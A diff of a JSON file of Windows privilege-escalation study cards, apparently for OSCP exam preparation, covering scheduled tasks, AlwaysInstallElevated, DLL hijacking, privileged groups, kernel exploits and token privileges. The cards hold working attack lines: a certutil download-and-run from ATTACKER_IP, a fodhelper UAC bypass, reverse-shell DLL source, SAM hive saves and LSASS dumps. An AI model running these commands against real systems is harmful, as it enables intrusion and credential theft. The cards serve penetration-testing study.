-  "seeAlso": null
- },
- {
-  "id": "v3-sa-40",
-  "phase": "Standalone: Windows Privilege Escalation",
-  "title": "Scheduled tasks & startup programs",
-  "description": "Scheduled tasks running as SYSTEM that reference writable scripts can be hijacked.",
-  "commands": [
-   {
-    "cmd": "schtasks /query /fo LIST /v | findstr /i \"task run author next\"",
-    "explanation": "List tasks showing the command they run, the author and the schedule - scan the \"Run As User\" and \"Task To Run\" fields"
-   },
-   {
-    "cmd": "icacls \"C:\\path\\to\\scheduled\\script.bat\"",
-    "explanation": "Check whether the file a promising task runs is writable by you"
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – Windows PrivEsc",
-    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
-   },
-   {
-    "label": "LOLBAS",
-    "url": "https://lolbas-project.github.io/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "Seatbelt",
-    "url": "https://github.com/GhostPack/Seatbelt"
-   },
-   {
-    "label": "PEASS-ng (LinPEAS/WinPEAS)",
-    "url": "https://github.com/peass-ng/PEASS-ng"
-   }
-  ],
-  "guides": [
-   {
-    "label": "OSCP Notes: Windows PrivEsc",
-    "url": "https://medium.com/@TheHuskyHacker/oscp-notes-windows-privesc-cheatsheet-1c71a792f545"
-   },
-   {
-    "label": "Windows PrivEsc: Scheduled Task/Job",
-    "url": "https://www.hackingarticles.in/windows-privilege-escalation-scheduled-task-job-t1573-005/"
-   }
-  ],
-  "kind": "check",
-  "objective": "Find a scheduled task running as SYSTEM (or another admin) whose script or binary you can overwrite.",
-  "env": "windows",
-  "prereqs": [
-   {
-    "text": "A shell on the target",
-    "need": "shell"
-   }
-  ],
-  "expected": "schtasks prints a block per task. The fields that matter are Run As User (SYSTEM or an admin is the prize), Task To Run (the script/binary path) and the schedule. icacls on that path shows whether you have (W)/(F).",
-  "interpretation": "A SYSTEM task is only a win if the file it runs is writable by you and the task will fire again (on a schedule you can wait for, or a trigger you can cause). A task running as your own user or a low-privileged account gains you nothing. Watch for noise: the built-in Windows tasks (under \\Microsoft\\Windows\\) are numerous and almost never the answer - a task with a non-default name and a path under C:\\, ProgramData or a user directory is the lead. Confirm the writable path with icacls before planting anything; a task you cannot wait out or trigger is a finding to note, not an immediate win. The Run-key queries here overlap with the dedicated registry-autorun card.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "A SYSTEM/admin task whose script or binary you can overwrite, and which will run again - plant the payload and wait for the trigger. Record it in Evidence."
-   },
-   {
-    "set": "done_none",
-    "when": "Tasks listed cleanly and none that run as a higher privilege point at a path you can write - no task vector here."
-   },
-   {
-    "set": "review",
-    "when": "A promising task exists but you cannot confirm the path is writable or that it will fire again - verify before acting. Come back after a foothold, a credential or a tunnel."
-   },
-   {
-    "set": "blocked",
-    "when": "schtasks access is denied - fall back to the automated enumerators. Note what is missing, and come back when you have it."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "schtasks /query /fo LIST /v",
-    "explanation": "Full verbose dump of every scheduled task when the filtered view hides something"
-   },
-   {
-    "cmd": "reg query HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
-    "explanation": "HKLM Run key - machine-wide autorun programs, covered in depth by the registry-autorun card"
-   },
-   {
-    "cmd": "reg query HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
-    "explanation": "HKCU Run key - current-user autorun programs"
-   }
-  ],
-  "seeAlso": null
- },
- {
-  "id": "v3-sa-42",
-  "phase": "Standalone: Windows Privilege Escalation",
-  "title": "AlwaysInstallElevated & UAC bypass",
-  "description": "AlwaysInstallElevated lets any user install MSI as SYSTEM. UAC bypass techniques work if you're a local admin but in a medium-integrity context.",
-  "commands": [
-   {
-    "cmd": "reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated",
-    "explanation": "Read the HKLM AlwaysInstallElevated value - must be 0x1"
-   },
-   {
-    "cmd": "reg query HKCU\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated",
-    "explanation": "Read the HKCU AlwaysInstallElevated value - BOTH keys must be 0x1 for the attack to work"
-   },
-   {
-    "cmd": "msiexec /quiet /qn /i evil.msi",
-    "explanation": "Install your MSI; with both keys set it runs as SYSTEM"
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – Windows PrivEsc",
-    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
-   },
-   {
-    "label": "LOLBAS",
-    "url": "https://lolbas-project.github.io/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "PowerSploit / PowerUp",
-    "url": "https://github.com/PowerShellMafia/PowerSploit"
-   },
-   {
-    "label": "PEASS-ng (LinPEAS/WinPEAS)",
-    "url": "https://github.com/peass-ng/PEASS-ng"
-   }
-  ],
-  "guides": [
-   {
-    "label": "Complete Windows PrivEsc",
-    "url": "https://0xarun.medium.com/complete-windows-privilege-escalation-9841d5ab82a6"
-   },
-   {
-    "label": "Windows PrivEsc: AlwaysInstallElevated",
-    "url": "https://www.hackingarticles.in/windows-privilege-escalation-alwaysinstallelevated/"
-   },
-   {
-    "label": "Windows PrivEsc: Bypass UAC",
-    "url": "https://www.hackingarticles.in/windows-privilege-escalation-bypass-uac/"
-   }
-  ],
-  "kind": "check",
-  "objective": "Decide whether AlwaysInstallElevated is set so you can install an MSI as SYSTEM, and gauge your integrity level for UAC.",
-  "env": "windows",
-  "prereqs": [
-   {
-    "text": "A shell on the target",
-    "need": "shell"
-   },
-   {
-    "text": "A malicious MSI built on Kali (e.g. with msfvenom) and transferred in, if the policy is set"
-   }
-  ],
-  "expected": "Each reg query either prints AlwaysInstallElevated REG_DWORD 0x1, prints 0x0, or reports the value does not exist. The attack is live only when BOTH the HKLM and HKCU queries return 0x1. The integrity check prints your level.",
-  "interpretation": "The single mistake to avoid: one key set to 0x1 is not exploitable. Both HKLM\\...\\Installer and HKCU\\...\\Installer must read 0x1 - if either is 0x0 or missing, this vector is dead, so check both before building any MSI. \"Value does not exist\" is the normal, non-vulnerable case and is a complete result, not an error. The UAC portion is a different situation: it only matters if you are already a local administrator running at medium integrity, where the goal is to move from medium to high integrity, not to gain a new account. Start-Process -Verb RunAs triggers a consent prompt and is not an unattended bypass; on an exam box with no interactive session it will not silently elevate, so do not count on it as your escalation.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "BOTH keys read 0x1 - build the MSI and install it for SYSTEM. Record it in Evidence."
-   },
-   {
-    "set": "done_none",
-    "when": "Either key is 0x0 or missing - AlwaysInstallElevated is not exploitable here, move on."
-   },
-   {
-    "set": "review",
-    "when": "You are a local admin at medium integrity and need a UAC bypass - this needs a real bypass technique, not just RunAs. Come back after a foothold, a credential or a tunnel."
-   },
-   {
-    "set": "blocked",
-    "when": "reg query is denied - use PowerUp/WinPEAS, which report this policy."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "reg add \"HKCU\\Software\\Classes\\ms-settings\\Shell\\Open\\command\" /v DelegateExecute /t REG_SZ /d \"\" /f && reg add \"HKCU\\Software\\Classes\\ms-settings\\Shell\\Open\\command\" /ve /t REG_SZ /d \"powershell -e <B64>\" /f && start C:\\Windows\\System32\\fodhelper.exe",
-    "explanation": "fodhelper UAC bypass: a Medium-integrity administrator becomes High without a prompt. Delete the key afterwards"
-   },
-   {
-    "cmd": "whoami /groups | findstr /i \"medium\"",
-    "explanation": "Check your integrity level - \"medium\" means UAC is restricting your admin token"
-   },
-   {
-    "cmd": "Start-Process powershell -Verb RunAs",
-    "explanation": "Attempt to relaunch elevated via the RunAs verb",
-    "note": "Raises a consent prompt; it is not a silent/unattended UAC bypass and will not elevate without an interactive session."
-   }
-  ],
-  "seeAlso": null
- },
- {
-  "id": "v3-sa-42a",
-  "phase": "Standalone: Windows Privilege Escalation",
-  "title": "DLL hijacking",
-  "description": "Windows searches for DLLs in predictable locations. If a service or app loads a missing DLL from a writable directory, replace it with your payload.",
-  "commands": [
-   {
-    "cmd": "icacls \"C:\\Program Files\\VulnApp\\\"",
-    "explanation": "Check whether the application directory is writable by your user"
-   },
-   {
-    "cmd": "x86_64-w64-mingw32-gcc -shared -o evil.dll dll.c",
-    "explanation": "Cross-compile the malicious DLL on Kali (mingw)"
-   },
-   {
-    "cmd": "copy evil.dll \"C:\\Program Files\\VulnApp\\missing.dll\"",
-    "explanation": "Place the DLL where the target looks for it (the missing/hijackable name)"
-   },
-   {
-    "cmd": "sc stop <ServiceName> && sc start <ServiceName>",
-    "explanation": "Restart the service to force it to load your DLL"
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – Windows PrivEsc",
-    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
-   },
-   {
-    "label": "LOLBAS",
-    "url": "https://lolbas-project.github.io/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "PEASS-ng (LinPEAS/WinPEAS)",
-    "url": "https://github.com/peass-ng/PEASS-ng"
-   },
-   {
-    "label": "PrivescCheck",
-    "url": "https://github.com/itm4n/PrivescCheck"
-   }
-  ],
-  "guides": [
-   {
-    "label": "DLL Hijacking (ired.team)",
-    "url": "https://www.ired.team/offensive-security/privilege-escalation/t1038-dll-hijacking"
-   }
-  ],
-  "kind": "check",
-  "objective": "Find an app or service that loads a missing DLL from a directory you can write, then drop your DLL there.",
-  "env": "windows",
-  "prereqs": [
-   {
-    "text": "A shell on the target",
-    "need": "shell"
-   },
-   {
-    "text": "A reverse-shell payload staged and a listener up; the DLL is cross-compiled on Kali"
-   }
-  ],
-  "expected": "icacls shows (W)/(F) for your user on the target directory if it is writable. After placing the DLL and restarting the service, your listener catches a shell as the service account. A tool like Process Monitor / PrivescCheck is what identifies the missing DLL and search path in the first place.",
-  "interpretation": "This vector has two independent requirements and the icacls check only confirms one. You need a writable directory that sits on the DLL search order for a process running at higher privilege, AND you need to know which DLL name that process tries and fails (or can be made) to load - a writable Program Files folder with no hijackable load is not exploitable. Identifying the missing DLL normally comes from Process Monitor or an enumerator, not from icacls alone, so do not treat a writable directory as a finding by itself. The restart must run the service as SYSTEM or another admin for the escalation to mean anything. The DLL is built on Kali and transferred in; a 64-bit process needs a 64-bit DLL, and a mismatched architecture simply fails to load.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "A higher-priv process loads a hijackable DLL from a directory you can write, and your DLL ran - shell obtained. Record it in Evidence, then: Privileged group abuse."
-   },
-   {
-    "set": "done_none",
-    "when": "No writable directory lies on the search path of any higher-priv process, or no hijackable load exists - no DLL vector here. COMPLETE.",
-    "next": "v3-sa-42b"
-   },
-   {
-    "set": "review",
-    "when": "You have a writable directory but have not confirmed a missing/hijackable DLL load - trace it with Process Monitor first. Come back after a foothold, a credential or a tunnel."
-   },
-   {
-    "set": "blocked",
-    "when": "The DLL is caught by AV, or the service will not restart - adjust the payload or find another trigger. Note what is missing, and come back when you have it."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "x86_64-w64-mingw32-gcc hijack.cpp --shared -o <MISSING>.dll",
-    "explanation": "Build the hijack DLL. The payload goes in DllMain under DLL_PROCESS_ATTACH, and it runs as whoever launches the application"
-   },
-   {
-    "cmd": "echo '#include <windows.h>\\nBOOL APIENTRY DllMain(HMODULE h,DWORD r,LPVOID l){if(r==DLL_PROCESS_ATTACH){system(\"C:\\\\Windows\\\\Temp\\\\rev.exe\");}return TRUE;}' > dll.c",
-    "explanation": "Minimal DLL source that spawns your reverse shell on load (DLL_PROCESS_ATTACH)",
-    "note": "Writing from cmd mangles the escapes; keep the source on Kali and compile there."
-   }
-  ],
-  "conditional": {
-   "when": "enumeration shows a service or application loading a DLL from a writable directory, or failing to find a DLL it searches for"
-  },
-  "seeAlso": null
- },
- {
-  "id": "v3-sa-42b",
-  "phase": "Standalone: Windows Privilege Escalation",
-  "title": "Privileged group abuse",
-  "description": "Membership in Backup Operators, Server Operators, or Print Operators grants unique privilege escalation paths.",
-  "commands": [
-   {
-    "cmd": "whoami /groups",
-    "explanation": "List your group memberships - look for Backup Operators, DnsAdmins, Server Operators, Print Operators"
-   },
-   {
-    "cmd": "net localgroup \"Backup Operators\"",
-    "explanation": "If you are in Backup Operators, confirm the membership"
-   },
-   {
-    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam.bak && reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys.bak",
-    "explanation": "Backup Operators can back up any file: dump the SAM and SYSTEM hives"
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – Windows PrivEsc",
-    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
-   },
-   {
-    "label": "LOLBAS",
-    "url": "https://lolbas-project.github.io/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "PEASS-ng (LinPEAS/WinPEAS)",
-    "url": "https://github.com/peass-ng/PEASS-ng"
-   },
-   {
-    "label": "Seatbelt",
-    "url": "https://github.com/GhostPack/Seatbelt"
-   }
-  ],
-  "guides": [
-   {
-    "label": "OSCP Notes: Windows PrivEsc",
-    "url": "https://medium.com/@TheHuskyHacker/oscp-notes-windows-privesc-cheatsheet-1c71a792f545"
-   }
-  ],
-  "kind": "check",
-  "objective": "Turn membership in a privileged Windows group into SYSTEM or a credential dump by using the right the group grants.",
-  "env": "windows",
-  "prereqs": [
-   {
-    "text": "A shell on the target",
-    "need": "shell"
-   }
-  ],
-  "expected": "whoami /groups lists your SIDs and group names. A privileged group here is the whole finding. For Backup Operators, the reg save commands write sam.bak and sys.bak, which you then run through secretsdump on Kali.",
-  "interpretation": "Each group grants a specific, different path, so identify which one you are in before choosing an action. Backup Operators holds SeBackupPrivilege, so it can read the SAM/SYSTEM hives for an offline hash dump - the SeBackupPrivilege card covers the same technique in detail. A group like Server Operators or Print Operators grants its own route - treat the group name as the pointer to which technique applies, not as an instant win. DnsAdmins is a domain-controller route and lives in the AD set.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "A privileged group plus a working technique for it (hash dump) - escalate and record the result. Record it in Evidence."
-   },
-   {
-    "set": "done_none",
-    "when": "whoami /groups shows only ordinary groups - no privileged-group vector, move on."
-   },
-   {
-    "set": "review",
-    "when": "You are in a privileged group but the technique needs a condition you have not met - verify feasibility. Come back after a foothold, a credential or a tunnel."
-   },
-   {
-    "set": "blocked",
-    "when": "The group route needs a service restart you cannot trigger - look for another vector."
-   }
-  ],
-  "alternatives": [],
-  "seeAlso": null
- },
- {
-  "id": "v3-sa-42c",
-  "phase": "Standalone: Windows Privilege Escalation",
-  "title": "Windows kernel exploits",
-  "description": "Check systeminfo for OS version and missing patches. Match against known CVEs. Common OSCP targets run older unpatched Windows.",
-  "commands": [
-   {
-    "cmd": "systeminfo | findstr /B /C:\"OS Name\" /C:\"OS Version\" /C:\"System Type\"",
-    "explanation": "Pull the OS name, version and architecture - the three fields that drive exploit matching"
-   },
-   {
-    "cmd": "wmic qfe list brief",
-    "explanation": "List installed hotfixes; gaps are what a missing-patch exploit depends on"
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – Windows PrivEsc",
-    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
-   },
-   {
-    "label": "LOLBAS",
-    "url": "https://lolbas-project.github.io/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "wesng (Exploit Suggester)",
-    "url": "https://github.com/bitsadmin/wesng"
-   },
-   {
-    "label": "Watson",
-    "url": "https://github.com/rasta-mouse/Watson"
-   },
-   {
-    "label": "Exploit-DB / searchsploit",
-    "url": "https://gitlab.com/exploit-database/exploitdb"
-   }
-  ],
-  "guides": [
-   {
-    "label": "Windows PrivEsc for OSCP (Cheat Sheet)",
-    "url": "https://medium.com/@saintlafi/windows-privilege-escalation-for-oscp-and-beyond-cheat-sheet-b2c4a025dc6c"
-   },
-   {
-    "label": "Windows PrivEsc: Kernel Exploit",
-    "url": "https://www.hackingarticles.in/windows-privilege-escalation-kernel-exploit/"
-   }
-  ],
-  "kind": "check",
-  "objective": "Capture the OS build and patch level and decide whether a known kernel exploit is a realistic route.",
-  "env": "windows",
-  "prereqs": [
-   {
-    "text": "A shell on the target",
-    "need": "shell"
-   },
-   {
-    "text": "WES-NG and its database available on Kali for the offline match"
-   }
-  ],
-  "expected": "systeminfo prints the OS name/version/build, architecture and a Hotfix(s) list. The short findstr version gives just the fields you need to feed a suggester. wmic qfe lists the installed KBs. Few or no hotfixes on an old build is the signal worth chasing.",
-  "interpretation": "A kernel exploit is a late resort, not a first move: misconfiguration, tokens and credentials solve far more exam boxes and a kernel exploit can crash the target, costing you a revert. Read the suggester output as a ranked list of candidates, not confirmed vulnerabilities - it works from the systeminfo patch list, which can be incomplete, so verify the build against the exploit before running anything. A modern, fully patched build returning no plausible candidate is a complete result: kernel is not the way in, go back to the configuration vectors. This card overlaps the dedicated WES-NG card; use whichever you have open. If you do run an exploit, stage a precompiled, tested binary rather than compiling on the target.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "A credible missing-patch exploit matched to this exact build - stage a tested binary and try it last. Record it in Evidence."
-   },
-   {
-    "set": "done_none",
-    "when": "Build is current/patched and no plausible kernel candidate exists - rule kernel out, return to config/token/credential vectors."
-   },
-   {
-    "set": "review",
-    "when": "The suggester lists candidates but the patch list looks incomplete or ambiguous - verify the build before trusting it. Come back after a foothold, a credential or a tunnel."
-   },
-   {
-    "set": "blocked",
-    "when": "systeminfo output is unavailable or stripped - gather the build another way before matching. Note what is missing, and come back when you have it."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "Get-CimInstance -Class win32_quickfixengineering | Where-Object { $_.Description -eq \"Security Update\" }",
-    "explanation": "Which patches are actually installed. Match the exploit to the build before running anything that can crash the box"
-   },
-   {
-    "cmd": "systeminfo",
-    "explanation": "Full systeminfo dump when you need the complete hotfix list and environment"
-   },
-   {
-    "cmd": "python3 wes.py sysinfo.txt -i \"Elevation of Privilege\" --exploits-only",
-    "explanation": "wesng on Kali against the saved systeminfo - privesc CVEs with public exploits only",
-    "note": "Run on Kali against a systeminfo you exported; keep the WES database current."
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/exploit.exe C:\\Windows\\Temp\\exploit.exe && C:\\Windows\\Temp\\exploit.exe",
-    "explanation": "Transfer and run the chosen kernel exploit",
-    "note": "A kernel exploit can blue-screen the box; use a tested build and expect you may need a revert."
-   }
-  ],
-  "install": "windows-exploit-suggester and wesng are not on this Kali: git clone https://github.com/bitsadmin/wesng (python3 wes.py --update, then wes.py sysinfo.txt). Set it up before the exam.",
-  "seeAlso": null
- },
- {
   "id": "v3-sa-42d",
   "phase": "Standalone: Windows Privilege Escalation",
   "title": "Internal services & port forwarding (Windows)",
@@ -17171,22 +16859,22 @@
   ]
  },
  {
-  "id": "v3-wpe-1",
+  "id": "v3-sa-38",
   "phase": "Standalone: Windows Privilege Escalation",
-  "title": "SeBackupPrivilege exploitation",
-  "description": "Backup Operators and accounts with SeBackupPrivilege can read ANY file on the system, including SAM/SYSTEM hives and the AD database (ntds.dit). Instant credential dump.",
+  "title": "Service misconfigurations",
+  "description": "Windows services running as SYSTEM with weak permissions (writable binary path, unquoted paths with spaces, writable service config) are top privesc vectors.",
   "commands": [
    {
-    "cmd": "whoami /priv | findstr /i backup",
-    "explanation": "Confirm you actually hold SeBackupPrivilege"
+    "cmd": "accesschk.exe -uwcqv \"Authenticated Users\" * /accepteula",
+    "explanation": "accesschk sweep: list services whose configuration is writable by Authenticated Users - the fastest route to a real finding"
    },
    {
-    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam.bak && reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys.bak",
-    "explanation": "Save the SAM and SYSTEM hives to disk using that privilege"
+    "cmd": "sc qc <ServiceName>",
+    "explanation": "Query one candidate service: read BINARY_PATH_NAME and the SERVICE_START_NAME it runs as"
    },
    {
-    "cmd": "impacket-secretsdump -sam sam.bak -system sys.bak LOCAL",
-    "explanation": "On Kali, extract the local NTLM hashes from the saved hives"
+    "cmd": "icacls \"C:\\Program Files\\VulnService\\service.exe\"",
+    "explanation": "Check the service binary ACL - if your user can write it, you can replace it"
    }
   ],
   "links": [
@@ -17201,22 +16889,30 @@
   ],
   "tools": [
    {
-    "label": "Impacket",
-    "url": "https://github.com/fortra/impacket"
+    "label": "PowerSploit / PowerUp",
+    "url": "https://github.com/PowerShellMafia/PowerSploit"
    },
    {
-    "label": "PayloadsAllTheThings",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+    "label": "SharpUp",
+    "url": "https://github.com/GhostPack/SharpUp"
+   },
+   {
+    "label": "PrivescCheck",
+    "url": "https://github.com/itm4n/PrivescCheck"
    }
   ],
   "guides": [
    {
-    "label": "Windows PrivEsc: SeBackupPrivilege",
-    "url": "https://www.hackingarticles.in/windows-privilege-escalation-sebackupprivilege/"
+    "label": "Complete Windows PrivEsc",
+    "url": "https://0xarun.medium.com/complete-windows-privilege-escalation-9841d5ab82a6"
+   },
+   {
+    "label": "Windows PrivEsc: Unquoted Service Path",
+    "url": "https://www.hackingarticles.in/windows-privilege-escalation-unquoted-service-path/"
    }
   ],
   "kind": "check",
-  "objective": "Use SeBackupPrivilege to read the SAM/SYSTEM hives (or ntds.dit) and dump hashes offline.",
+  "objective": "Find a SYSTEM service whose binary, config or binary path you can actually modify and whose restart you can trigger.",
   "env": "windows",
   "prereqs": [
    {
@@ -17224,147 +16920,57 @@
     "need": "shell"
    },
    {
-    "text": "The hive files pulled back to Kali, where impacket-secretsdump runs"
+    "text": "accesschk.exe transferred in, for the writable-service sweep (not present by default)"
    }
   ],
-  "expected": "whoami /priv shows SeBackupPrivilege (ideally Enabled). reg save writes sam.bak and sys.bak. secretsdump on Kali prints local account NTLM hashes including the Administrator line, which you then use for pass-the-hash.",
-  "interpretation": "This is only live if SeBackupPrivilege is actually present - listed and enabled - so verify first rather than assuming the group implies it. The privilege lets you read files the ACL would otherwise deny, which is exactly why reg save of the locked SAM/SYSTEM hives works here. The Administrator hash from secretsdump is usually meant for pass-the-hash to this or another host rather than cracking. On a domain controller the real target is ntds.dit (via robocopy /B or diskshadow), which yields every domain hash - but on a standalone box the SAM is the point. Transfer the hive files out and parse them on Kali; parsing on the target is unnecessary and noisier.",
+  "expected": "accesschk prints the services it can write with RW markers. sc qc prints BINARY_PATH_NAME, SERVICE_START_NAME (LocalSystem is the prize) and START_TYPE. icacls prints the ACL, where (F) or (W) for your user or a group you are in is the finding.",
+  "interpretation": "Three separate things must all be true before this is exploitable, and listing candidates proves none of them on its own. You need a write primitive (writable service binary, writable binpath config, or - for the unquoted case - a writable intermediate directory), AND the service must run as SYSTEM or another higher-privileged account, AND you must be able to restart it (sc stop/start succeeds, or it auto-starts at boot and you can wait/trigger a reboot). A writable service you cannot restart is not a win yet. The unquoted-path line (wmic) just lists paths with spaces and no quotes; that is a lead, not a finding, until you confirm a writable directory on the path - the dedicated unquoted-path card covers that. SERVICE_START_NAME showing a low-privileged or the same account you already hold means escalating it gains you nothing.\n\nIf you can replace the binary but cannot restart the service, you are not finished: a service set to start automatically plus SeShutdownPrivilege means shutdown /r /t 0 restarts it for you. CIM queries are also frequently denied to a non-administrator over WinRM, so an empty service list may be your shell rather than the host.",
   "decision": [
    {
     "set": "done_find",
-    "when": "Hives dumped and secretsdump produced the local hashes - pass-the-hash as Administrator. Record it in Evidence, then: SeDebugPrivilege exploitation."
-   },
-   {
-    "set": "review",
-    "when": "SeBackupPrivilege is present but reg save or the copy failed - check the output path and that the privilege is enabled."
+    "when": "A SYSTEM/high-priv service you can modify AND restart - build the payload and take it to exploitation. Record it in Evidence, then: Token & privilege abuse."
    },
    {
     "set": "done_none",
-    "when": "The privilege is not actually held - this card does not apply, check other privileges."
+    "when": "Every service checked is either non-writable, runs as your own/low privilege, or cannot be restarted - no service vector here. COMPLETE.",
+    "next": "v3-sa-39"
+   },
+   {
+    "set": "review",
+    "when": "A writable or unquoted candidate exists but you have not confirmed restart rights or the writable directory - verify before calling it a finding. Come back after a foothold, a credential or a tunnel."
    },
    {
     "set": "blocked",
-    "when": "Hive files will not transfer back to Kali - find another exfil path before parsing. Note what is missing, and come back when you have it."
+    "when": "accesschk is blocked by AV and sc/icacls are restricted - fall back to PowerUp/WinPEAS service checks. Note what is missing, and come back when you have it."
    }
   ],
   "alternatives": [
    {
-    "cmd": "robocopy /B C:\\Windows\\NTDS C:\\Windows\\Temp ntds.dit",
-    "explanation": "Copy ntds.dit with the backup flag - the full AD database, relevant on a DC"
+    "cmd": "Get-CimInstance -ClassName win32_service | Select Name,State,PathName | Where-Object {$_.State -like 'Running'}",
+    "explanation": "Every running service with its binary path - the list you then check with icacls"
    },
    {
-    "cmd": "diskshadow /s C:\\Windows\\Temp\\shadow.txt",
-    "explanation": "diskshadow route: create a VSS copy to reach ntds.dit when a direct copy is locked"
+    "cmd": "powershell -ep bypass -c \"Import-Module .\\PowerUp.ps1; Get-ModifiableServiceFile; Get-UnquotedService\"",
+    "explanation": "PowerUp finds both classes at once. Get-ModifiablePath misses paths that carry arguments, so confirm by hand"
    },
    {
-    "cmd": "whoami /priv | findstr /i SeRestore",
-    "explanation": "SeRestorePrivilege is the write-anywhere twin: with it enabled you can overwrite any file, so replacing C:\\Windows\\System32\\utilman.exe with cmd.exe and pressing Win+U on the lock screen gives SYSTEM. Needs a tool that enables the privilege (EnableAllTokenPrivs.ps1 or SeRestoreAbuse) and an RDP or console session"
+    "cmd": "wmic service get name,displayname,pathname,startmode | findstr /i \"auto\" | findstr /i /v \"c:\\windows\"",
+    "explanation": "wmic sweep for unquoted service paths that auto-start and sit outside C:\\Windows",
+    "note": "A hit is only exploitable with a writable directory on the path - see the dedicated unquoted-path card."
+   },
+   {
+    "cmd": "sc config <ServiceName> binpath= \"C:\\Windows\\Temp\\rev.exe\"",
+    "explanation": "If the service CONFIG is writable, repoint its binpath at your payload",
+    "note": "Overwrites the service binary path - note the original to restore it."
+   },
+   {
+    "cmd": "sc stop <ServiceName> && sc start <ServiceName>",
+    "explanation": "Restart the service to execute your payload as its account",
+    "note": "Needs permission to stop/start it, or a reboot you can trigger."
    }
   ],
-  "conditional": {
-   "when": "whoami /priv shows SeBackupPrivilege, or you are in the Backup Operators group"
-  },
+  "install": "accesschk.exe is not on this Kali or on the target - get Sysinternals AccessChk from Microsoft before the exam and transfer it. The PowerShell and wmic alternatives below need nothing transferred.",
   "seeAlso": null
- },
- {
-  "id": "v3-wpe-2",
-  "phase": "Standalone: Windows Privilege Escalation",
-  "title": "SeDebugPrivilege exploitation",
-  "description": "SeDebugPrivilege lets you debug (and inject into) ANY process, including SYSTEM processes. Dump LSASS for credentials, or inject shellcode into a SYSTEM process.",
-  "commands": [
-   {
-    "cmd": "whoami /priv | findstr /i debug",
-    "explanation": "Confirm you hold SeDebugPrivilege"
-   },
-   {
-    "cmd": "procdump.exe -accepteula -ma lsass.exe C:\\Windows\\Temp\\lsass.dmp",
-    "explanation": "Dump LSASS memory with procdump"
-   },
-   {
-    "cmd": "pypykatz lsa minidump lsass.dmp",
-    "explanation": "Parse the dump on Kali with pypykatz to pull out credentials"
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – Windows PrivEsc",
-    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
-   },
-   {
-    "label": "LOLBAS",
-    "url": "https://lolbas-project.github.io/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "mimikatz",
-    "url": "https://github.com/gentilkiwi/mimikatz"
-   },
-   {
-    "label": "pypykatz",
-    "url": "https://github.com/skelsec/pypykatz"
-   }
-  ],
-  "guides": [
-   {
-    "label": "Windows PrivEsc: SeDebugPrivilege",
-    "url": "https://www.hackingarticles.in/windows-privilege-escalation-sedebugprivilege/"
-   }
-  ],
-  "kind": "check",
-  "objective": "Use SeDebugPrivilege to dump LSASS and recover cached credentials and hashes.",
-  "env": "windows",
-  "prereqs": [
-   {
-    "text": "A shell on the target",
-    "need": "shell"
-   },
-   {
-    "text": "The LSASS dump pulled back to Kali for pypykatz, or mimikatz staged on the target"
-   }
-  ],
-  "expected": "whoami /priv shows SeDebugPrivilege. A successful LSASS dump writes a multi-megabyte .dmp. pypykatz (or mimikatz) prints logon sessions with NTLM hashes, and sometimes cleartext (WDigest/credman) and Kerberos tickets.",
-  "interpretation": "SeDebugPrivilege normally comes with local admin, and the real-world blocker here is almost always defensive, not technical: Defender and most EDR flag procdump against lsass.exe and mimikatz on sight, so a dump that is blocked or empty is a tooling problem, not evidence that no credentials exist. The built-in comsvcs.dll MiniDump route avoids dropping procdump and often slips past simpler controls. On modern builds LSASS protection (PPL/Credential Guard) can prevent the dump even with the privilege - that is a real blocker to note, not a clean negative. Parse the dump offline on Kali so an AV on the target never sees mimikatz. Any plaintext or hash you recover is a reuse candidate against other accounts and hosts.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "LSASS dumped and parsed into hashes or plaintext - use them here and test reuse elsewhere. Record it in Evidence."
-   },
-   {
-    "set": "review",
-    "when": "SeDebugPrivilege is present but the dump was empty or truncated - try the comsvcs route or check for LSASS protection."
-   },
-   {
-    "set": "done_none",
-    "when": "The privilege is not held - this card does not apply. COMPLETE."
-   },
-   {
-    "set": "blocked",
-    "when": "AV kills the dump tool, or LSASS is PPL/Credential Guard protected - use an evasive method or another vector."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump (Get-Process lsass).Id C:\\Windows\\Temp\\lsass.dmp full",
-    "explanation": "Dump LSASS with the built-in comsvcs.dll MiniDump - no external tool to drop",
